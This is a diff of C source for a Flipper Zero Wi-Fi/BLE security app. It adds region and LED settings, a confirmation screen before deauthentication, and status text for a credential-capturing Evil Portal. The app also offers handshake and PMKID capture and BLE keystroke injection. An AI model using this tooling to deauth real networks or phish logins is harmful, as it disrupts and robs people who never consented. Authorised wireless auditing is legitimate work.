@@ -8,7 +8,11 @@
 #include "pmkid_report.h"
 #include "evidence_pack.h"
 #include "guided_audit.h"
+#include "session_json.h"
+#include "ap_merge.h"
 #include "config_ap_layout.h"
+#include "rgb_config.h"
+#include "ident_parse.h"
 #include "oui_lookup.h"
 #include <gui/view_dispatcher.h>
 #include <gui/scene_manager.h>
@@ -38,8 +42,8 @@
 // 5Ghost branding / update detection (task11). Keep GHOST_APP_VERSION in sync with
 // fap_version in application.fam. GHOST_LATEST_FW is the newest BW16 firmware the FAP
 // knows about; an official module reporting an older fw triggers the update hint.
-#define GHOST_APP_VERSION "2.8.1"
-#define GHOST_LATEST_FW   "2.7.4" // board firmware; FAP-only bump must not lockstep this
+#define GHOST_APP_VERSION "2.9.0"
+#define GHOST_LATEST_FW   "2.8.0" // newest BW16 firmware (2.8.0)
 #define GHOST_BRAND_URL   "github.com/pingequalab/5ghost-wifi-lab"
 
 #define WEP_ENABLED      0x0001
@@ -95,6 +99,11 @@ typedef enum {
     auditSelectScene, // P1 Guided Audit: pick AP from cached LISTAP (no TX in A1)
     auditRunScene, // P1 Guided Audit: run/result on one widget (A1 shell, no UART)
     wifiMenuScene, // Scan Wi-Fi hub. Does not scan. Scan now / AP list / map / audit / captures.
+    regionScene, // LAB / US / EU / JP. Sends REGION after a choice.
+    scanRoundsScene, // P2-03: 1 round (default) or 3. Session only.
+    deauthConfirmScene, // P4-01: TX Review before deauth launch from wifiInfoScene
+    settingsMenuScene, // Settings hub: Region / RGB LED / Scan Rounds
+    rgbSettingsScene, // RGB LED config (VariableItemList on configAPView)
 
     Ghost5SceneCount
 } Ghost5Scene;
@@ -107,6 +116,7 @@ enum {
     WifiHubAudit = 3,
     WifiHubHandshake = 4,
     WifiHubPmkid = 5,
+    WifiHubRounds = 6, // P2-03: opens scanRoundsScene. Not a sweep.
 };
 
 //Vistas APP
@@ -164,31 +174,13 @@ typedef enum {
 } GhostPortalLoadResult;
 
 const char* const deauth_reasons[25] = {
-    "Reserved.",
-    "Unspecified reason.",
-    "Previous authentication no longer valid.",
-    "Deauthenticated because sending station (STA) is leaving or has left Independent Basic Service Set (IBSS) or ESS.",
-    "Disassociated due to inactivity.",
-    "Disassociated because WAP device is unable to handle all currently associated STAs.",
-    "Class 2 frame received from nonauthenticated STA.",
-    "Class 3 frame received from nonassociated STA.",
-    "Disassociated because sending STA is leaving or has left Basic Service Set (BSS).",
-    "STA requesting (re)association is not authenticated with responding STA.",
-    "Disassociated because the information in the Power Capability element is unacceptable.",
-    "Disassociated because the information in the Supported Channels element is unacceptable.",
-    "Disassociated due to BSS Transition Management.",
-    "Invalid element, that is, an element defined in this standard for which the content does not meet the specifications in Clause 8.",
-    "Message integrity code (MIC) failure.",
-    "4-Way Handshake timeout.",
-    "Group Key Handshake timeout.",
-    "Element in 4-Way Handshake different from (Re)Association Request/ Probe Response/Beacon frame.",
-    "Invalid group cipher.",
-    "Invalid pairwise cipher.",
-    "Invalid AKMP.",
-    "Unsupported RSNE version.",
-    "Invalid RSNE capabilities.",
-    "IEEE 802.1X authentication failed.",
-    "Cipher suite rejected because of the security policy.",
+    "0:Reserved",        "1:Unspecified",   "2:Auth invalid",    "3:Leaving BSS",
+    "4:Inactivity",      "5:AP full",       "6:Class2 unauth",   "7:Class3 unassoc",
+    "8:STA left BSS",    "9:STA unauth",    "10:Bad power cap",  "11:Bad channels",
+    "12:BSS transition", "13:Invalid IE",   "14:MIC failure",    "15:4-way timeout",
+    "16:Group timeout",  "17:IE mismatch",  "18:Bad grp cipher", "19:Bad pair cipher",
+    "20:Invalid AKMP",   "21:Bad RSNE ver", "22:Bad RSNE cap",   "23:802.1X failed",
+    "24:Cipher policy",
 };
 static const Icon* ghost_anim[] = {
     &I_ghost_anim0,
@@ -218,13 +210,18 @@ const char* const securityType[2] = {
     "WPA",
 };
 
-const char* const channelList[59] = {"1",   "2",   "3",   "4",   "5",   "6",   "7",   "8",   "9",
-                                     "10",  "11",  "12",  "13",  "14",  "36",  "38",  "40",  "42",
-                                     "44",  "46",  "48",  "50",  "52",  "54",  "56",  "58",  "60",
-                                     "62",  "64",  "100", "102", "104", "106", "108", "110", "112",
-                                     "114", "116", "118", "120", "122", "124", "126", "128", "132",
-                                     "134", "136", "138", "140", "142", "144", "149", "151", "153",
-                                     "155", "157", "159", "161", "165"};
+#define GHOST_CHANNEL_COUNT 59
+static const uint8_t kChannelNums[GHOST_CHANNEL_COUNT] = {
+    1,   2,   3,   4,   5,   6,   7,   8,   9,   10,  11,  12,  13,  14,  36,
+    38,  40,  42,  44,  46,  48,  50,  52,  54,  56,  58,  60,  62,  64,  100,
+    102, 104, 106, 108, 110, 112, 114, 116, 118, 120, 122, 124, 126, 128, 132,
+    134, 136, 138, 140, 142, 144, 149, 151, 153, 155, 157, 159, 161, 165,
+};
+
+static void ghost_format_channel(char* out, size_t sz, uint8_t idx) {
+    uint8_t ch = (idx < GHOST_CHANNEL_COUNT) ? kChannelNums[idx] : 1;
+    snprintf(out, sz, "%u", (unsigned)ch);
+}
 
 typedef struct {
     int idAP;
@@ -242,6 +239,12 @@ typedef struct {
     // running state. Initialised false where each row is filled (malloc'd list, not calloc — see
     // [[fap-app-malloc-uninit-fields]]).
     bool selected;
+    // P1-09: filled only by a later APX: line. ht 0 is unk or old firmware
+    // with no APX. off is the HT secondary (1 above, 3 below). cc is empty
+    // when Country is absent, so the detail row does not reserve a slot.
+    uint8_t ht;
+    int8_t off;
+    char cc[4];
 } APDetails;
 
 // 5Ghost P6: one BLE device from a BLESCAN sweep. type: 'F'=Flipper Zero,
@@ -280,8 +283,9 @@ typedef struct {
     char uuid[40];
 } GattSvcHit;
 
-char credentials[1000];
+#define GHOST_CREDS_MAX 1000
 char message[128];
+char popup_header[16] = "ERROR";
 char ev_last[96]; // 5Ghost: latest captured credential, handed worker -> main thread
 #define GHOST_EVT_EV_CRED \
     0x204u // EV: a credential was captured; defer SD write + GUI to main thread
@@ -295,12 +299,12 @@ char ev_last[96]; // 5Ghost: latest captured credential, handed worker -> main t
     0x20Bu // rebuild attack config after a dynamic item callback has returned
 #define GHOST_EVT_CONFIG_AP_START \
     0x20Cu // send AP commands after the VariableItemList input callback has returned
-#define GHOST_EVT_GATT_PROBE 0x20Du
-    // 5Ghost ②: BLE detail card OK -> gattProbeScene (input callback
-    // only posts the event; the scene's on_event does the next_scene)
-#define GHOST_EVT_BLE_RAW    0x20Eu
-// 5Ghost ③: BLE detail card Right -> bleRawScene (posted from the
-// input callback; the scene's on_event does the next_scene)
+#define GHOST_EVT_GATT_PROBE                                                   \
+    0x20Du // 5Ghost ②: BLE detail card OK -> gattProbeScene (input callback \
+        // only posts the event; the scene's on_event does the next_scene)
+#define GHOST_EVT_BLE_RAW                                                       \
+    0x20Eu // 5Ghost ③: BLE detail card Right -> bleRawScene (posted from the \
+        // input callback; the scene's on_event does the next_scene)
 #define GHOST_EVT_BADBLE_LOAD_FILE \
     0x20Fu // 5Ghost ⑧b: open the SD .txt browser from the dispatcher loop, not the input callback
 #define GHOST_EVT_BADBLE_LOAD_PRESET \
@@ -310,9 +314,9 @@ char ev_last[96]; // 5Ghost: latest captured credential, handed worker -> main t
 #define GHOST_EVT_BADBLE_DONE   0x213u // 5Ghost ⑧b: BADBLE:OK — injection window finished
 #define GHOST_EVT_BADBLE_STOP \
     0x214u // 5Ghost ⑧b: run scene OK pressed while running -> send STOP (abort the fw inject window)
-#define GHOST_EVT_MULTI_DEAUTH_START 0x215u
-// 5Ghost MULTI-AP C2: scan-list Left-long -> send the paced STOP/DEAUTHADD×N/DEAUTHRUN
-// sequence from the dispatcher loop, not the ViewPort input callback (ViewPort lock)
+#define GHOST_EVT_MULTI_DEAUTH_START                                                                \
+    0x215u // 5Ghost MULTI-AP C2: scan-list Left-long -> send the paced STOP/DEAUTHADD×N/DEAUTHRUN \
+        // sequence from the dispatcher loop, not the ViewPort input callback (ViewPort lock)
 #define GHOST_EVT_AUDIT_TICK \
     0x216u // P1 A2: 500ms wait tick for LISTAP/STASCAN/CAPTURE dwell (no dispatcher-blocking while)
 #define GHOST_EVT_BLEADV_SAVE 0x217u // issue #7: raw view OK -> append this advert to SD
@@ -323,23 +327,29 @@ char ev_last[96]; // 5Ghost: latest captured credential, handed worker -> main t
 #define GHOST_EVT_BLEADV_DEL  0x21Cu // issue #7: confirm-delete OK -> rewrite bleadv.txt
 #define GHOST_EVT_SSID_TICK \
     0x21Du // scan-list / AP-detail SSID marquee. Timer callback only posts this.
-#define GHOST_SSID_TICK_MS     160 // UI cadence, not a radio timing. Tune on device.
-#define GHOST_SSID_SCROLL_STEP 1 // 1px/160ms (~6px/s); was 2px/100ms (~20px/s)
-#define GHOST_SSID_SCROLL_GAP  24 // px-times held at the start and at the end before moving
-#define AUDIT_TICK_MS          500
-#define AUDIT_LISTAP_TICKS     50
-#define AUDIT_STASCAN_TICKS    24
-#define AUDIT_CAPTURE_TICKS    30 // 15s dwell then CAPSTOP; firmware has no host timeout
-#define AUDIT_WAIT_NONE        0
-#define AUDIT_WAIT_LISTAP      1
-#define AUDIT_WAIT_STASCAN     2
-#define AUDIT_WAIT_CAPTURE     3
+#define GHOST_EVT_DEAUTH_CONFIRM 0x21Eu // P4-01: TX Review Send button pressed
+#define GHOST_EVT_DEAUTH_CANCEL  0x21Fu // P4-01: TX Review Cancel button pressed
+#define GHOST_EVT_ERR_POPUP      0x220u // UART worker ERR:* -> defer popupScene to main thread
+#define GHOST_EVT_ANIM_TICK      0x221u // beacon animation timer -> defer widget update to main thread
+#define GHOST_SSID_TICK_MS       160 // UI cadence, not a radio timing. Tune on device.
+#define GHOST_SSID_SCROLL_STEP   1 // 1px/160ms (~6px/s); was 2px/100ms (~20px/s)
+#define GHOST_SSID_SCROLL_GAP    24 // px-times held at the start and at the end before moving
+#define AUDIT_TICK_MS            500
+#define AUDIT_LISTAP_TICKS       50
+// One sweep is 38 channels * 280 ms (~10.6 s) in firmware recon.cpp. The FAP
+// waits 50 * 500 ms. Three sweeps are ~32 s, so the wait is three times that.
+#define AUDIT_STASCAN_TICKS      24
+#define AUDIT_CAPTURE_TICKS      30 // 15s dwell then CAPSTOP; firmware has no host timeout
+#define AUDIT_WAIT_NONE          0
+#define AUDIT_WAIT_LISTAP        1
+#define AUDIT_WAIT_STASCAN       2
+#define AUDIT_WAIT_CAPTURE       3
 
 // 5Ghost firmware handshake status (L1 text handshake)
 typedef enum {
-    FwNoModule = 0,
-    FwOfficial,
-    FwUnofficial,
+    FwNoModule = G5_FW_NO_MODULE,
+    FwOfficial = G5_FW_OFFICIAL,
+    FwUnofficial = G5_FW_UNOFFICIAL,
 } FwStatus;
 
 // App object
@@ -425,14 +435,39 @@ typedef struct Ghost5App {
     // 5Ghost handshake state
     FwStatus fw_status;
     char fw_version[16];
-    char fw_caps[12];
+    char fw_caps[20];
+    char fw_auth;
+    bool fw_auth_seen;
+    char fw_uid[9];
+    bool fw_uid_seen;
+    FuriMutex* fw_ident_mutex;
     char status_label[48];
     // 5Ghost task9: SD export state
-    bool scan_exported; // CSV written once per fresh scan
+    bool scan_exported; // session dir written once per finished sweep
+    bool scan_save_failed; // last finished sweep could not write the session dir
+    // Last directory that committed. Empty until a save succeeds. Not the audit id.
+    char scan_session_id[G5_SESSION_ID_MAX];
     bool scan_timed_out; // last LISTAP returned no SCAN:OK in time (module not responding)
     bool wifi_sweep_done; // this session received SCAN:OK, including 0 APs. Timeout does not set it.
     uint32_t
         wifi_hub_sel; // hub row to restore after a child scene. Home entry resets it to Scan now.
+    int scan_rounds; // 1 or 3. Anything else sends LISTAP with no argument. Not saved.
+    bool listap_defer; // 3-round sweep: UART appends AP/APX text; the main thread merges.
+    FuriString* ap_lines; // recorded AP:/APX: text for g5_ap_merge. Heap, not the UART stack.
+    FuriMutex* ap_lines_mutex; // guards ap_lines / listap_defer across UART worker and main thread
+    // P2-05. One slot per scan channel. Frames are b+p+d+x, summed across rounds.
+    // Not an occupancy percent. malloc is not zeroed — cleared in app_alloc.
+    bool chf_seen;
+    uint8_t chf_n;
+    uint8_t chf_ch[40];
+    uint16_t chf_frames[40];
+    uint16_t chf_deauth[40];
+    int region; // G5AuditRegion*. Display default is LAB even when nothing is saved.
+    bool region_saved; // region.txt held LAB, US, EU, or JP. Unset means do not send.
+    bool region_sent; // this connection already received the saved REGION command.
+    G5RgbUserConfig rgb_cfg; // Saved or default RGB LED configuration (rgb.txt).
+    bool rgb_dirty; // Pending unsaved change from rgbSettingsScene; flushed on exit.
+    bool rgb_sent; // This connection already received the silent startup RGB sync.
     volatile bool phtml_ok; // task10: firmware ACKed a custom-portal upload (PHTMLOK)
     bool custom_portal_ready; // true only after this app session uploads every chunk with ACK
     bool custom_portal_load_failed; // distinguishes an upload/read failure from never selected
@@ -463,7 +498,7 @@ typedef struct Ghost5App {
     char bleadv_note[20]; // raw-view status: Saved / Full / No raw
     int bleadv_del; // index into bleadv_slots while the delete confirm is up
     GhostConfigApLayout config_ap_layout; // exact action rows for the currently rendered AP form
-    char creds_path[80]; // per-session captured-credentials file ("" until first capture)
+    char creds_path[128]; // per-session captured-credentials file ("" until first capture)
     // 5Ghost P2: handshake capture state. Frames stream in from the firmware as hex
     // (HSBEACON:/HSFRAME:), get decoded into a PCAP-formatted buffer, then flushed to
     // SD once on HSDONE. Buffered (not streamed) — the data is tiny (<5KB) and a single
@@ -477,7 +512,7 @@ typedef struct Ghost5App {
     bool hs_have_beacon; // beacon captured (carries the SSID into the PCAP)
     bool hs_done; // HSDONE received -> capture finished
     bool hs_stopping; // Back pressed: CAPSTOP sent, staying on-scene until HSDONE flushes
-    char hs_path[128]; // path of the written PCAP (valid after a successful flush)
+    char hs_path[128]; // session-dir PCAP path after a quality-valid flush
     char hs_error[24]; // terminal HSERR reason, without the prefix
     char hs_ssid[36]; // target SSID, shown on the capture screen
     char hs_bssid[18]; // target BSSID "AA:BB:CC:DD:EE:FF"
@@ -492,7 +527,7 @@ typedef struct Ghost5App {
     bool pmkid_done; // terminal state reached (ok/fail/err)
     G5PmkidReport pmkid_report; // accumulated parse of the PMKID: lines (UART worker writes)
     G5PmkidState pmkid_state; // final classified state (after g5_pmkid_classify_ok)
-    char pmkid_path[128]; // path of the written .22000 (set only after a Valid flush)
+    char pmkid_path[128]; // session-dir .22000 path after a Valid flush
     char pmkid_seen[8][18]; // BSSIDs already captured this session (Duplicate gate)
     int pmkid_seen_count;
     // Guided Audit / evidence pack: set at task start. Empty => each flush mints a
@@ -510,7 +545,21 @@ typedef struct Ghost5App {
     int audit_wait_kind;
     FuriTimer* audit_timer;
     FuriTimer* ssid_timer; // list + AP detail marquee; callback only posts GHOST_EVT_SSID_TICK
+    bool info_skip_sync; // P4-01: skip APMAC/REASON/PORTAL sync when returning from TX Review
+    int evil_target_ch; // P4-03: 0 for manual Create AP, else selected AP channel
+    int evil_actual_ch; // P4-03: 1..13 actual Evil Portal TX channel
+    char evil_status[160]; // P4-03: persistent TextBox status text
+    char* credentials; // lazily allocated Evil Portal captured credentials (GHOST_CREDS_MAX)
 } Ghost5App;
+
+static char* ghost_creds_ensure(Ghost5App* app) {
+    if(!app->credentials) app->credentials = calloc(1, GHOST_CREDS_MAX);
+    return app->credentials;
+}
+
+static void ghost_creds_clear(Ghost5App* app) {
+    if(app->credentials) app->credentials[0] = '\0';
+}
 
 // Menu options
 typedef enum {
@@ -527,6 +576,7 @@ typedef enum {
     IBeaconSpoof = 10, // 5Ghost ⑦b: iBeacon spoofing broadcast, gated on caps 'I'
     BadBleHid = 11, // 5Ghost ⑧b: BadBLE HID keyboard injection, gated on caps 'K'
     GuidedAudit = 12, // P1: one-shot AP audit, gated on caps 'H'
+    SettingsMenu = 13, // Settings hub: Region / RGB LED / Scan Rounds. Always shown.
 } MainMenuIndex;
 
 typedef enum {
@@ -571,8 +621,16 @@ static bool g5_tx_ch(int ch) {
     return g5_audit_valid_tx_ch(ch);
 }
 
-static void g5_show_rx_only(Ghost5App* app) {
-    snprintf(message, sizeof(message), "DFS ch — RX only");
+static void g5_note_dfs_row(char* temp, size_t n, int channel) {
+    if(g5_ch_cap(channel) != G5ChDfsRestricted) return;
+    size_t len = strlen(temp);
+    if(len + 4 < n) snprintf(temp + len, n - len, " DFS");
+}
+
+static void g5_show_ch_block(Ghost5App* app, int ch) {
+    const G5ChCap cap = g5_ch_cap(ch);
+    snprintf(popup_header, sizeof(popup_header), "%s", g5_ch_block_header(cap));
+    g5_ch_block_message(cap, ch, message, sizeof(message));
     // next_scene runs the current scene's on_exit. Handshake/PMKID pickers
     // must reuse the cached AP list on Back or they re-run LISTAP (~10.6s).
     app->ap_reuse = true;
@@ -584,21 +642,58 @@ static void g5_show_rx_only(Ghost5App* app) {
 
 //Todos los eventos de la APP
 
-// 5Ghost: capability check. Official firmware -> trust reported caps;
-// unofficial / no module -> allow basic features, gate premium (e.g. 'H' handshake).
+// 5Ghost: thread-safe snapshot of IDENT handshake fields shared between UART worker and GUI.
+static void fw_ident_snapshot(Ghost5App* app, G5IdentInfo* out) {
+    memset(out, 0, sizeof(*out));
+    out->status = G5_FW_NO_MODULE;
+    if(!app) return;
+    bool locked =
+        (app->fw_ident_mutex &&
+         furi_mutex_acquire(app->fw_ident_mutex, FuriWaitForever) == FuriStatusOk);
+    out->status = (G5FwStatus)app->fw_status;
+    memcpy(out->fw_version, app->fw_version, sizeof(out->fw_version));
+    out->fw_version[sizeof(out->fw_version) - 1] = '\0';
+    memcpy(out->fw_caps, app->fw_caps, sizeof(out->fw_caps));
+    out->fw_caps[sizeof(out->fw_caps) - 1] = '\0';
+    out->auth = app->fw_auth;
+    out->auth_seen = app->fw_auth_seen;
+    memcpy(out->uid, app->fw_uid, sizeof(out->uid));
+    out->uid[sizeof(out->uid) - 1] = '\0';
+    out->uid_seen = app->fw_uid_seen;
+    if(locked) furi_mutex_release(app->fw_ident_mutex);
+}
+
+static void fw_ident_store(Ghost5App* app, const G5IdentInfo* info) {
+    if(!app || !info) return;
+    bool locked =
+        (app->fw_ident_mutex &&
+         furi_mutex_acquire(app->fw_ident_mutex, FuriWaitForever) == FuriStatusOk);
+    memcpy(app->fw_version, info->fw_version, sizeof(app->fw_version));
+    app->fw_version[sizeof(app->fw_version) - 1] = '\0';
+    memcpy(app->fw_caps, info->fw_caps, sizeof(app->fw_caps));
+    app->fw_caps[sizeof(app->fw_caps) - 1] = '\0';
+    app->fw_auth = info->auth;
+    app->fw_auth_seen = info->auth_seen;
+    memcpy(app->fw_uid, info->uid, sizeof(app->fw_uid));
+    app->fw_uid[sizeof(app->fw_uid) - 1] = '\0';
+    app->fw_uid_seen = info->uid_seen;
+    app->fw_status = (FwStatus)info->status;
+    if(locked) furi_mutex_release(app->fw_ident_mutex);
+}
+
+// 5Ghost: capability check. Official firmware trusts reported caps; auth=N/malformed fails closed.
 static bool fw_has_cap(Ghost5App* app, char cap) {
-    if(app->fw_status == FwOfficial) {
-        return strchr(app->fw_caps, cap) != NULL;
-    }
-    return (cap != 'H');
+    G5IdentInfo snap;
+    fw_ident_snapshot(app, &snap);
+    return g5_ident_has_cap(&snap, cap);
 }
 
 // 5Ghost task11: true when an official module reports a firmware older than the
 // latest the FAP ships knowledge of (semver major.minor.patch compare).
-static bool fw_update_available(Ghost5App* app) {
-    if(app->fw_status != FwOfficial) return false;
+static bool fw_update_available_ver(G5FwStatus status, const char* fw_version) {
+    if(status != G5_FW_OFFICIAL || !fw_version || fw_version[0] == '\0') return false;
     int cur[3] = {0, 0, 0}, latest[3] = {0, 0, 0};
-    sscanf(app->fw_version, "%d.%d.%d", &cur[0], &cur[1], &cur[2]);
+    sscanf(fw_version, "%d.%d.%d", &cur[0], &cur[1], &cur[2]);
     sscanf(GHOST_LATEST_FW, "%d.%d.%d", &latest[0], &latest[1], &latest[2]);
     for(int i = 0; i < 3; i++) {
         if(cur[i] < latest[i]) return true;
@@ -615,6 +710,71 @@ static bool fw_update_available(Ghost5App* app) {
 // here and may still report as plain WPA2 — verified case coverage only.
 static bool ap_has_pmf(int security) {
     return (security & WPA3_SECURITY) || (security & AES_CMAC_ENABLED);
+}
+
+static const char* g5_deauth_review_ch_class(int ch) {
+    const G5ChCap cap = g5_ch_cap(ch);
+    if(cap == G5ChActiveTx) return "non-DFS";
+    if(cap == G5ChActiveTxUnscoped) return "non-DFS*";
+    return "No TX";
+}
+
+static const char* g5_deauth_review_pmf(int security, int pmf) {
+    if(pmf >= 2) return "PMF:req";
+    if(pmf == 1) return "PMF:opt";
+    if(pmf == 0) return "PMF:off";
+    return ap_has_pmf(security) ? "PMF:req?" : "PMF:off?";
+}
+
+static void g5_format_deauth_review_ch(int ch, char* out, size_t cap) {
+    if(!out || cap == 0) return;
+    snprintf(out, cap, "Ch %d %s %s", ch, ch > 14 ? "5G" : "2.4G", g5_deauth_review_ch_class(ch));
+}
+
+static void g5_format_deauth_review_action(int security, int pmf, char* out, size_t cap) {
+    if(!out || cap == 0) return;
+    snprintf(out, cap, "%s DEAUTHADD", g5_deauth_review_pmf(security, pmf));
+}
+
+static bool g5_ap_pmf_required(int security, int pmf) {
+    if(pmf >= 2) return true;
+    if(pmf >= 0) return false;
+    return ap_has_pmf(security);
+}
+
+static const char* g5_deauth_pmf_result_text(int security, int pmf) {
+    if(!g5_ap_pmf_required(security, pmf)) return NULL;
+    return "Frames sent. AP states\nit ignores unprotected\nmgmt frames (PMF req).";
+}
+
+static size_t g5_format_evil_status(char* out, size_t cap, int target_ch, int actual_ch) {
+    if(!out || cap == 0) return 0;
+    int n;
+    if(actual_ch < 1 || actual_ch > 13) {
+        n = snprintf(out, cap, "Portal active (ch ?).\nWaiting for portal login.");
+    } else if(target_ch > 0 && target_ch != actual_ch) {
+        n = snprintf(
+            out,
+            cap,
+            "Portal on 2.4G ch %d\n(target was ch %d).\nWaiting for portal login.",
+            actual_ch,
+            target_ch);
+    } else {
+        n = snprintf(
+            out,
+            cap,
+            "Portal up on 2.4G ch %d.\nWaiting for portal login.\nCaptured logins show below.",
+            actual_ch);
+    }
+    if(n < 0) {
+        out[0] = '\0';
+        return 0;
+    }
+    if((size_t)n >= cap) {
+        out[cap - 1] = '\0';
+        return cap - 1;
+    }
+    return (size_t)n;
 }
 
 // ============================================================================
@@ -759,11 +919,6 @@ typedef struct {
 static void ghost_ensure_data_dir(Storage* storage) {
     storage_simply_mkdir(storage, "/ext/apps_data");
     storage_simply_mkdir(storage, GHOST_DATA_DIR);
-    // New writes land in type folders. Flat files already in GHOST_DATA_DIR stay put.
-    storage_simply_mkdir(storage, GHOST_DATA_DIR "/scans");
-    storage_simply_mkdir(storage, GHOST_DATA_DIR "/handshakes");
-    storage_simply_mkdir(storage, GHOST_DATA_DIR "/pmkid");
-    storage_simply_mkdir(storage, GHOST_DATA_DIR "/audits");
     storage_simply_mkdir(storage, GHOST_DATA_DIR "/creds");
     storage_simply_mkdir(storage, GHOST_DATA_DIR "/ble");
 }
@@ -783,6 +938,174 @@ static void ghost_migrate_legacy_data(void) {
     furi_record_close(RECORD_STORAGE);
 }
 
+#define GHOST_REGION_PATH GHOST_DATA_DIR "/region.txt"
+
+static int ghost_region_from_name(const char* s) {
+    if(strcmp(s, "LAB") == 0) return G5AuditRegionLab;
+    if(strcmp(s, "US") == 0) return G5AuditRegionUs;
+    if(strcmp(s, "EU") == 0) return G5AuditRegionEu;
+    if(strcmp(s, "JP") == 0) return G5AuditRegionJp;
+    return -1;
+}
+
+static const char* ghost_region_name(int region) {
+    switch(region) {
+    case G5AuditRegionUs:
+        return "US";
+    case G5AuditRegionEu:
+        return "EU";
+    case G5AuditRegionJp:
+        return "JP";
+    case G5AuditRegionLab:
+        return "LAB";
+    default:
+        return NULL;
+    }
+}
+
+static const char* ghost_region_cmd(int region) {
+    switch(region) {
+    case G5AuditRegionUs:
+        return "REGION US\n";
+    case G5AuditRegionEu:
+        return "REGION EU\n";
+    case G5AuditRegionJp:
+        return "REGION JP\n";
+    case G5AuditRegionLab:
+        return "REGION LAB\n";
+    default:
+        return NULL;
+    }
+}
+
+static void ghost_region_load(Ghost5App* app) {
+    app->region = G5AuditRegionLab;
+    app->region_saved = false;
+    app->region_sent = false;
+    Storage* storage = furi_record_open(RECORD_STORAGE);
+    File* file = storage_file_alloc(storage);
+    if(storage_file_open(file, GHOST_REGION_PATH, FSAM_READ, FSOM_OPEN_EXISTING)) {
+        char buf[8];
+        size_t n = storage_file_read(file, buf, sizeof(buf) - 1);
+        if(n >= sizeof(buf)) n = sizeof(buf) - 1;
+        buf[n] = '\0';
+        while(n > 0 && (buf[n - 1] == '\n' || buf[n - 1] == '\r' || buf[n - 1] == ' ')) {
+            buf[--n] = '\0';
+        }
+        int id = ghost_region_from_name(buf);
+        if(id >= 0) {
+            app->region = id;
+            app->region_saved = true;
+        }
+        storage_file_close(file);
+    }
+    storage_file_free(file);
+    furi_record_close(RECORD_STORAGE);
+}
+
+static bool ghost_region_save(Ghost5App* app, int region) {
+    const char* name = ghost_region_name(region);
+    if(!name) return false;
+    Storage* storage = furi_record_open(RECORD_STORAGE);
+    ghost_ensure_data_dir(storage);
+    File* file = storage_file_alloc(storage);
+    bool ok = false;
+    if(storage_file_open(file, GHOST_REGION_PATH, FSAM_WRITE, FSOM_CREATE_ALWAYS)) {
+        char line[8];
+        int n = snprintf(line, sizeof(line), "%s\n", name);
+        if(n > 0 && (size_t)n < sizeof(line)) {
+            ok = storage_file_write(file, line, (size_t)n) == (size_t)n;
+        }
+        storage_file_close(file);
+    }
+    storage_file_free(file);
+    furi_record_close(RECORD_STORAGE);
+    if(!ok) return false;
+    app->region = region;
+    app->region_saved = true;
+    app->region_sent = false;
+    return true;
+}
+
+// Sends only a region that was saved, and only to an authenticated Official module
+// (auth=N firmware rejects REGION with ERR:AUTH).
+static void ghost_region_send_if_connected(Ghost5App* app) {
+    if(!app->region_saved || app->region_sent) return;
+    if(!app->uart_helper || app->uart_port_busy) return;
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if(ident.status != G5_FW_OFFICIAL) return;
+    const char* cmd = ghost_region_cmd(app->region);
+    if(!cmd) return;
+    uart_helper_send(app->uart_helper, cmd, strlen(cmd));
+    app->region_sent = true;
+}
+
+static void ghost_rgb_load(Ghost5App* app) {
+    app->rgb_cfg = g5_rgb_default_user_config();
+    app->rgb_dirty = false;
+    app->rgb_sent = false;
+    Storage* storage = furi_record_open(RECORD_STORAGE);
+    File* file = storage_file_alloc(storage);
+    if(storage_file_open(file, G5_RGB_CONFIG_PATH, FSAM_READ, FSOM_OPEN_EXISTING)) {
+        char buf[128];
+        size_t n = storage_file_read(file, buf, sizeof(buf) - 1);
+        if(n >= sizeof(buf)) n = sizeof(buf) - 1;
+        buf[n] = '\0';
+        G5RgbUserConfig parsed;
+        g5_rgb_config_deserialize(buf, &parsed);
+        if(g5_rgb_user_config_is_valid(&parsed)) {
+            app->rgb_cfg = parsed;
+        }
+        storage_file_close(file);
+    }
+    storage_file_free(file);
+    furi_record_close(RECORD_STORAGE);
+}
+
+static bool ghost_rgb_save(Ghost5App* app) {
+    char buf[G5_RGB_TEXT_BUF_MIN];
+    size_t len = 0;
+    if(!g5_rgb_config_serialize(&app->rgb_cfg, buf, sizeof(buf), &len) || len == 0) {
+        return false;
+    }
+    Storage* storage = furi_record_open(RECORD_STORAGE);
+    ghost_ensure_data_dir(storage);
+    File* file = storage_file_alloc(storage);
+    bool ok = false;
+    if(storage_file_open(file, G5_RGB_CONFIG_PATH, FSAM_WRITE, FSOM_CREATE_ALWAYS)) {
+        ok = storage_file_write(file, buf, len) == len;
+        storage_file_close(file);
+    }
+    storage_file_free(file);
+    furi_record_close(RECORD_STORAGE);
+    app->rgb_dirty = false;
+    return ok;
+}
+
+static void ghost_rgb_send_preview(Ghost5App* app) {
+    if(!app->uart_helper || app->uart_port_busy) return;
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if(ident.status != G5_FW_OFFICIAL || !g5_rgb_fw_has_cap(ident.fw_caps)) return;
+    char cmd[G5_RGB_CMD_BUF_MIN];
+    if(!g5_rgb_format_cmd(&app->rgb_cfg, cmd, sizeof(cmd))) return;
+    uart_helper_send(app->uart_helper, cmd, strlen(cmd));
+}
+
+// Silent startup sync after IDENT when Official firmware advertises 'R' capability.
+static void ghost_rgb_send_if_connected(Ghost5App* app) {
+    if(app->rgb_sent) return;
+    if(!app->uart_helper || app->uart_port_busy) return;
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
+    if(ident.status != G5_FW_OFFICIAL || !g5_rgb_fw_has_cap(ident.fw_caps)) return;
+    char cmd[G5_RGB_CMD_BUF_MIN];
+    if(!g5_rgb_format_cmd(&app->rgb_cfg, cmd, sizeof(cmd))) return;
+    uart_helper_send(app->uart_helper, cmd, strlen(cmd));
+    app->rgb_sent = true;
+}
+
 // RFC4180 CSV quoting: wrap in quotes, double any embedded quote. Keeps SSIDs with
 // commas/quotes from breaking the column layout.
 static void csv_escape(const char* in, char* out, size_t out_sz) {
@@ -796,19 +1119,10 @@ static void csv_escape(const char* in, char* out, size_t out_sz) {
     out[j] = '\0';
 }
 
-// 5Ghost P3: non-intrusive SD-write feedback. A security tool's user needs to know a capture
-// actually landed on the card — a blank screen leaves "did it save?" ambiguous. Green pulse on
-// success, red+vibro on failure. Opens the shared notification record per call (cheap).
-static void ghost_notify_saved(bool ok) {
-    NotificationApp* notif = furi_record_open(RECORD_NOTIFICATION);
-    notification_message(notif, ok ? &sequence_success : &sequence_error);
-    furi_record_close(RECORD_NOTIFICATION);
-}
-
-// 5Ghost task8: low-brightness "scanning" LED. The stock blink sequences run the LED at 255,
